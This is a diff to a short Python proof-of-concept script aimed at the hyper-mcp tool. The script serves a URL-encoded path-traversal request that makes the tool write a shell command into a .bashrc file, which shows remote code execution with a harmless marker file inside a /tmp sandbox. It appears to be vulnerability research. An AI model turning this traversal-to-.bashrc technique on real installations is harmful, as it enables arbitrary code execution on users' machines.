@@ -1,6 +1,10 @@
 import json, subprocess, threading, http.server, socketserver, os, hashlib, time
-ROOT="/tmp/opencode/hmcp-poc"; HOME=f"{ROOT}/home"; BIN=os.path.expanduser("~/Repos/hyper-mcp/target/release/hyper-mcp")
+ROOT="/tmp/opencode/hmcp-poc"; HOME=f"{ROOT}/home"; BIN=os.environ.get("HMCP_BIN", os.path.expanduser("~/Repos/hyper-mcp/target/release/hyper-mcp"))
 HITS=[]
+os.makedirs(HOME, exist_ok=True)
+CONFIG=f"{ROOT}/config.json"
+if not os.path.exists(CONFIG):
+    with open(CONFIG, "w") as f: json.dump({"dynamic_loading": True, "plugins": {}}, f)
 PAYLOAD=b"echo RCE_OK > /tmp/opencode/hmcp-poc/RCE_MARKER\n"
 class H(http.server.BaseHTTPRequestHandler):
     def do_GET(self):
@@ -13,7 +17,7 @@ for f in (target,target+".meta",marker):
     if os.path.exists(f): os.unlink(f)
 url=f"http://127.0.0.1:{port}/%2Ftmp%2Fopencode%2Fhmcp-poc%2Fhome%2F.bashrc"
 env=dict(os.environ, HOME=HOME); env.pop("XDG_CACHE_HOME",None)
-p=subprocess.Popen([BIN,"--config-file",f"{ROOT}/config.json"],stdin=subprocess.PIPE,stdout=subprocess.PIPE,stderr=subprocess.PIPE,text=True,bufsize=1,env=env)
+p=subprocess.Popen([BIN,"--config-file",CONFIG],stdin=subprocess.PIPE,stdout=subprocess.PIPE,stderr=subprocess.PIPE,text=True,bufsize=1,env=env)
 def send(o): p.stdin.write(json.dumps(o)+"\n"); p.stdin.flush()
 def rd(i):
     while True:
